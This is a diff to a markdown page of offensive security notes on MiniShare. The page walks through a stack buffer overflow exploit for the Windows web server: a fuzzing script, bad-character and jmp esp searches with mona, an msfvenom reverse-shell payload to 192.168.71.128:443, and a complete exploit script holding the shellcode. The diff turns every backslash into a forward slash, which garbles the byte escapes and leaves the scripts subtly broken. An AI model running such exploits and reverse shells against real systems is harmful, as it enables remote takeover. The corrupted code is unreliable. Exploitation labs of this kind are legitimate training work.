@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for MiniShare, with practical commands, exploitation
   workflow, validation steps, and pentesting context.
@@ -38,7 +38,7 @@ bcdedit.exe /set {current} nx AlwaysOff
 ```
 
 4. Copy this [script ](https://www.immunityinc.com/products/debugger/) to a.py file:
-5. Paste the script into `c:\Program Files\Immunity Inc\Immunity Debugger\PyCommands`
+5. Paste the script into `c:/Program Files/Immunity Inc/Immunity Debugger/PyCommands`
 6. Finalement on devra installer [MiniShare](https://sourceforge.net/projects/minishare/files/latest/download)
 
 ![](<../../../.gitbook/assets/Pasted image 20231220232456.png>)
@@ -71,16 +71,16 @@ def exploit():
 
             s.connect((ip_address, port))
 
-            print("\n[+] Sending %d bytes" % total_length)
+            print("/n[+] Sending %d bytes" % total_length)
 
-            s.send(b"GET " + b"\x41" * total_length + b" HTTP/1.1\r\n\r\n")
+            s.send(b"GET " + b"/x41" * total_length + b" HTTP/1.1/r/n/r/n")
             s.recv(1024)
             s.close() 
 
             total_length += 100
         except:
-            print("\n[!] The service seems to have crashed\n")
-            print("\n[i] The service crashed with a total of %d bytes sent" % total_length)
+            print("/n[!] The service seems to have crashed/n")
+            print("/n[i] The service crashed with a total of %d bytes sent" % total_length)
             sys.exit(1)
 
 if __name__ == '__main__':
@@ -127,20 +127,20 @@ def exploit():
 
         s.connect((ip_address, port))    
 
-        s.send(b"GET " + payload + b" HTTP/1.1\r\n\r\n")
+        s.send(b"GET " + payload + b" HTTP/1.1/r/n/r/n")
         s.recv(1024)
         s.close() 
 
     except:
-        print("\n[!] The service seems to have crashed\n")
+        print("/n[!] The service seems to have crashed/n")
         sys.exit(1)
 
 if __name__ == '__main__':
     exploit()
 ```
 
-\
-\- We need to copy the EIP:
+/
+/- We need to copy the EIP:
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221191506.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -179,12 +179,12 @@ def exploit():
 
         s.connect((ip_address, port))
  
-        s.send(b"GET " + payload + b" HTTP/1.1\r\n\r\n")
+        s.send(b"GET " + payload + b" HTTP/1.1/r/n/r/n")
         s.recv(1024)
         s.close() 
 
     except:
-        print("\n[!] The service seems to have crashed\n")
+        print("/n[!] The service seems to have crashed/n")
         sys.exit(1)
 
 if __name__ == '__main__':
@@ -221,12 +221,12 @@ def exploit():
 
         s.connect((ip_address, port))
 
-        s.send(b"GET " + payload + b" HTTP/1.1\r\n\r\n")
+        s.send(b"GET " + payload + b" HTTP/1.1/r/n/r/n")
         s.recv(1024)
         s.close() 
 
     except:
-        print("\n[!] The service seems to have crashed\n")
+        print("/n[!] The service seems to have crashed/n")
         sys.exit(1)
 
 if __name__ == '__main__':
@@ -241,7 +241,7 @@ if __name__ == '__main__':
 * With this command we create the bytearray file:
 
 ```
-!mona bytearray -cpb '\x00'
+!mona bytearray -cpb '/x00'
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221193225.png" alt=""><figcaption></figcaption></figure>
@@ -274,14 +274,14 @@ impacket-smbserver smbFolder $(pwd) -smb2support
     before_eip = b"A"*offset
     eip = b"B"*4
 
-    badchars = (b"\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10\x11\x12\x13\x14\x15\x16\x17\x18\x19\x1a\x1b\x1c\x1d\x1e\x1f\x20"
-    b"\x21\x22\x23\x24\x25\x26\x27\x28\x29\x2a\x2b\x2c\x2d\x2e\x2f\x30\x31\x32\x33\x34\x35\x36\x37\x38\x39\x3a\x3b\x3c\x3d\x3e\x3f\x40"
-    b"\x41\x42\x43\x44\x45\x46\x47\x48\x49\x4a\x4b\x4c\x4d\x4e\x4f\x50\x51\x52\x53\x54\x55\x56\x57\x58\x59\x5a\x5b\x5c\x5d\x5e\x5f\x60"
-    b"\x61\x62\x63\x64\x65\x66\x67\x68\x69\x6a\x6b\x6c\x6d\x6e\x6f\x70\x71\x72\x73\x74\x75\x76\x77\x78\x79\x7a\x7b\x7c\x7d\x7e\x7f\x80"
-    b"\x81\x82\x83\x84\x85\x86\x87\x88\x89\x8a\x8b\x8c\x8d\x8e\x8f\x90\x91\x92\x93\x94\x95\x96\x97\x98\x99\x9a\x9b\x9c\x9d\x9e\x9f\xa0"
-    b"\xa1\xa2\xa3\xa4\xa5\xa6\xa7\xa8\xa9\xaa\xab\xac\xad\xae\xaf\xb0\xb1\xb2\xb3\xb4\xb5\xb6\xb7\xb8\xb9\xba\xbb\xbc\xbd\xbe\xbf\xc0"
-    b"\xc1\xc2\xc3\xc4\xc5\xc6\xc7\xc8\xc9\xca\xcb\xcc\xcd\xce\xcf\xd0\xd1\xd2\xd3\xd4\xd5\xd6\xd7\xd8\xd9\xda\xdb\xdc\xdd\xde\xdf\xe0"
-    b"\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xea\xeb\xec\xed\xee\xef\xf0\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff")
+    badchars = (b"/x01/x02/x03/x04/x05/x06/x07/x08/x09/x0a/x0b/x0c/x0d/x0e/x0f/x10/x11/x12/x13/x14/x15/x16/x17/x18/x19/x1a/x1b/x1c/x1d/x1e/x1f/x20"
+    b"/x21/x22/x23/x24/x25/x26/x27/x28/x29/x2a/x2b/x2c/x2d/x2e/x2f/x30/x31/x32/x33/x34/x35/x36/x37/x38/x39/x3a/x3b/x3c/x3d/x3e/x3f/x40"
+    b"/x41/x42/x43/x44/x45/x46/x47/x48/x49/x4a/x4b/x4c/x4d/x4e/x4f/x50/x51/x52/x53/x54/x55/x56/x57/x58/x59/x5a/x5b/x5c/x5d/x5e/x5f/x60"
+    b"/x61/x62/x63/x64/x65/x66/x67/x68/x69/x6a/x6b/x6c/x6d/x6e/x6f/x70/x71/x72/x73/x74/x75/x76/x77/x78/x79/x7a/x7b/x7c/x7d/x7e/x7f/x80"
+    b"/x81/x82/x83/x84/x85/x86/x87/x88/x89/x8a/x8b/x8c/x8d/x8e/x8f/x90/x91/x92/x93/x94/x95/x96/x97/x98/x99/x9a/x9b/x9c/x9d/x9e/x9f/xa0"
+    b"/xa1/xa2/xa3/xa4/xa5/xa6/xa7/xa8/xa9/xaa/xab/xac/xad/xae/xaf/xb0/xb1/xb2/xb3/xb4/xb5/xb6/xb7/xb8/xb9/xba/xbb/xbc/xbd/xbe/xbf/xc0"
+    b"/xc1/xc2/xc3/xc4/xc5/xc6/xc7/xc8/xc9/xca/xcb/xcc/xcd/xce/xcf/xd0/xd1/xd2/xd3/xd4/xd5/xd6/xd7/xd8/xd9/xda/xdb/xdc/xdd/xde/xdf/xe0"
+    b"/xe1/xe2/xe3/xe4/xe5/xe6/xe7/xe8/xe9/xea/xeb/xec/xed/xee/xef/xf0/xf1/xf2/xf3/xf4/xf5/xf6/xf7/xf8/xf9/xfa/xfb/xfc/xfd/xfe/xff")
 
     payload = before_eip + eip + badchars
 
@@ -292,12 +292,12 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 
             s.connect((ip_address, port))
          
-            s.send(b"GET " + payload + b" HTTP/1.1\r\n\r\n")
+            s.send(b"GET " + payload + b" HTTP/1.1/r/n/r/n")
             s.recv(1024)
             s.close() 
 
         except:
-            print("\n[!] The service seems to have crashed\n")
+            print("/n[!] The service seems to have crashed/n")
             sys.exit(1)
 
     if __name__ == '__main__':
@@ -310,7 +310,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 * Our effects of the comparison:
 
 ```
-!mona compare -a 0x03C238D0 -f C:\Users\jordan\Desktop\Analysis\bytearray.bin
+!mona compare -a 0x03C238D0 -f C:/Users/jordan/Desktop/Analysis/bytearray.bin
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221194335.png" alt="" width="563"><figcaption></figcaption></figure>
@@ -318,7 +318,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 * We overwrite the file without unwanted characters and remove it from our script:
 
 ```bash
-!mona bytearray -cpb '\x00\x0d'
+!mona bytearray -cpb '/x00/x0d'
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221194544.png" alt=""><figcaption></figcaption></figure>
@@ -333,7 +333,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 * If we use the following command, in this case we will get an error stating that no pointers exist:
 
 ```
-!mona find -s '\xFF\xE4' -m minishare.exe
+!mona find -s '/xFF/xE4' -m minishare.exe
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221225723.png" alt=""><figcaption></figcaption></figure>
@@ -353,7 +353,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 * Now let's generate the shell code to do the reverse shell:
 
 ```bash
-msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71.128 LPORT=443 -e x86/shikata_ga_nai EXITFUNC=thread -f c -b '\x00\x0d' 
+msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71.128 LPORT=443 -e x86/shikata_ga_nai EXITFUNC=thread -f c -b '/x00/x0d' 
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221224519.png" alt="" width="563"><figcaption></figcaption></figure>
@@ -375,46 +375,46 @@ offset = 1787
 before_eip = b"A"*offset
 eip = pack("<L", 0x7616be7f)
 
-shellcode = (b"\xda\xd9\xd9\x74\x24\xf4\x58\x2b\xc9\xbf\xd3\xb2\xb4\xc4"
-b"\xb1\x52\x83\xe8\xfc\x31\x78\x13\x03\xab\xa1\x56\x31\xb7"
-b"\x2e\x14\xba\x47\xaf\x79\x32\xa2\x9e\xb9\x20\xa7\xb1\x09"
-b"\x22\xe5\x3d\xe1\x66\x1d\xb5\x87\xae\x12\x7e\x2d\x89\x1d"
-b"\x7f\x1e\xe9\x3c\x03\x5d\x3e\x9e\x3a\xae\x33\xdf\x7b\xd3"
-b"\xbe\x8d\xd4\x9f\x6d\x21\x50\xd5\xad\xca\x2a\xfb\xb5\x2f"
-b"\xfa\xfa\x94\xfe\x70\xa5\x36\x01\x54\xdd\x7e\x19\xb9\xd8"
-b"\xc9\x92\x09\x96\xcb\x72\x40\x57\x67\xbb\x6c\xaa\x79\xfc"
-b"\x4b\x55\x0c\xf4\xaf\xe8\x17\xc3\xd2\x36\x9d\xd7\x75\xbc"
-b"\x05\x33\x87\x11\xd3\xb0\x8b\xde\x97\x9e\x8f\xe1\x74\x95"
-b"\xb4\x6a\x7b\x79\x3d\x28\x58\x5d\x65\xea\xc1\xc4\xc3\x5d"
-b"\xfd\x16\xac\x02\x5b\x5d\x41\x56\xd6\x3c\x0e\x9b\xdb\xbe"
-b"\xce\xb3\x6c\xcd\xfc\x1c\xc7\x59\x4d\xd4\xc1\x9e\xb2\xcf"
-b"\xb6\x30\x4d\xf0\xc6\x19\x8a\xa4\x96\x31\x3b\xc5\x7c\xc1"
-b"\xc4\x10\xd2\x91\x6a\xcb\x93\x41\xcb\xbb\x7b\x8b\xc4\xe4"
-b"\x9c\xb4\x0e\x8d\x37\x4f\xd9\x72\x6f\x08\x99\x1b\x72\x96"
-b"\x98\x60\xfb\x70\xf0\x86\xaa\x2b\x6d\x3e\xf7\xa7\x0c\xbf"
-b"\x2d\xc2\x0f\x4b\xc2\x33\xc1\xbc\xaf\x27\xb6\x4c\xfa\x15"
-b"\x11\x52\xd0\x31\xfd\xc1\xbf\xc1\x88\xf9\x17\x96\xdd\xcc"
-b"\x61\x72\xf0\x77\xd8\x60\x09\xe1\x23\x20\xd6\xd2\xaa\xa9"
-b"\x9b\x6f\x89\xb9\x65\x6f\x95\xed\x39\x26\x43\x5b\xfc\x90"
-b"\x25\x35\x56\x4e\xec\xd1\x2f\xbc\x2f\xa7\x2f\xe9\xd9\x47"
-b"\x81\x44\x9c\x78\x2e\x01\x28\x01\x52\xb1\xd7\xd8\xd6\xd1"
-b"\x35\xc8\x22\x7a\xe0\x99\x8e\xe7\x13\x74\xcc\x11\x90\x7c"
-b"\xad\xe5\x88\xf5\xa8\xa2\x0e\xe6\xc0\xbb\xfa\x08\x76\xbb"
-b"\x2e")
+shellcode = (b"/xda/xd9/xd9/x74/x24/xf4/x58/x2b/xc9/xbf/xd3/xb2/xb4/xc4"
+b"/xb1/x52/x83/xe8/xfc/x31/x78/x13/x03/xab/xa1/x56/x31/xb7"
+b"/x2e/x14/xba/x47/xaf/x79/x32/xa2/x9e/xb9/x20/xa7/xb1/x09"
+b"/x22/xe5/x3d/xe1/x66/x1d/xb5/x87/xae/x12/x7e/x2d/x89/x1d"
+b"/x7f/x1e/xe9/x3c/x03/x5d/x3e/x9e/x3a/xae/x33/xdf/x7b/xd3"
+b"/xbe/x8d/xd4/x9f/x6d/x21/x50/xd5/xad/xca/x2a/xfb/xb5/x2f"
+b"/xfa/xfa/x94/xfe/x70/xa5/x36/x01/x54/xdd/x7e/x19/xb9/xd8"
+b"/xc9/x92/x09/x96/xcb/x72/x40/x57/x67/xbb/x6c/xaa/x79/xfc"
+b"/x4b/x55/x0c/xf4/xaf/xe8/x17/xc3/xd2/x36/x9d/xd7/x75/xbc"
+b"/x05/x33/x87/x11/xd3/xb0/x8b/xde/x97/x9e/x8f/xe1/x74/x95"
+b"/xb4/x6a/x7b/x79/x3d/x28/x58/x5d/x65/xea/xc1/xc4/xc3/x5d"
+b"/xfd/x16/xac/x02/x5b/x5d/x41/x56/xd6/x3c/x0e/x9b/xdb/xbe"
+b"/xce/xb3/x6c/xcd/xfc/x1c/xc7/x59/x4d/xd4/xc1/x9e/xb2/xcf"
+b"/xb6/x30/x4d/xf0/xc6/x19/x8a/xa4/x96/x31/x3b/xc5/x7c/xc1"
+b"/xc4/x10/xd2/x91/x6a/xcb/x93/x41/xcb/xbb/x7b/x8b/xc4/xe4"
+b"/x9c/xb4/x0e/x8d/x37/x4f/xd9/x72/x6f/x08/x99/x1b/x72/x96"
+b"/x98/x60/xfb/x70/xf0/x86/xaa/x2b/x6d/x3e/xf7/xa7/x0c/xbf"
+b"/x2d/xc2/x0f/x4b/xc2/x33/xc1/xbc/xaf/x27/xb6/x4c/xfa/x15"
+b"/x11/x52/xd0/x31/xfd/xc1/xbf/xc1/x88/xf9/x17/x96/xdd/xcc"
+b"/x61/x72/xf0/x77/xd8/x60/x09/xe1/x23/x20/xd6/xd2/xaa/xa9"
+b"/x9b/x6f/x89/xb9/x65/x6f/x95/xed/x39/x26/x43/x5b/xfc/x90"
+b"/x25/x35/x56/x4e/xec/xd1/x2f/xbc/x2f/xa7/x2f/xe9/xd9/x47"
+b"/x81/x44/x9c/x78/x2e/x01/x28/x01/x52/xb1/xd7/xd8/xd6/xd1"
+b"/x35/xc8/x22/x7a/xe0/x99/x8e/xe7/x13/x74/xcc/x11/x90/x7c"
+b"/xad/xe5/x88/xf5/xa8/xa2/x0e/xe6/xc0/xbb/xfa/x08/x76/xbb"
+b"/x2e")
 
-payload = before_eip + eip + b"\x90"*16 + shellcode
+payload = before_eip + eip + b"/x90"*16 + shellcode
 
 def exploit():
     try:
         s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         s.settimeout(7)
         s.connect((ip_address, port))
-        s.send(b"GET " + payload + b" HTTP/1.1\r\n\r\n")
+        s.send(b"GET " + payload + b" HTTP/1.1/r/n/r/n")
         s.recv(1024)
         s.close() 
  
      except:
-         print("\n[!] The service seems to have crashed\n")
+         print("/n[!] The service seems to have crashed/n")
          sys.exit(1)
  
  if __name__ == '__main__':
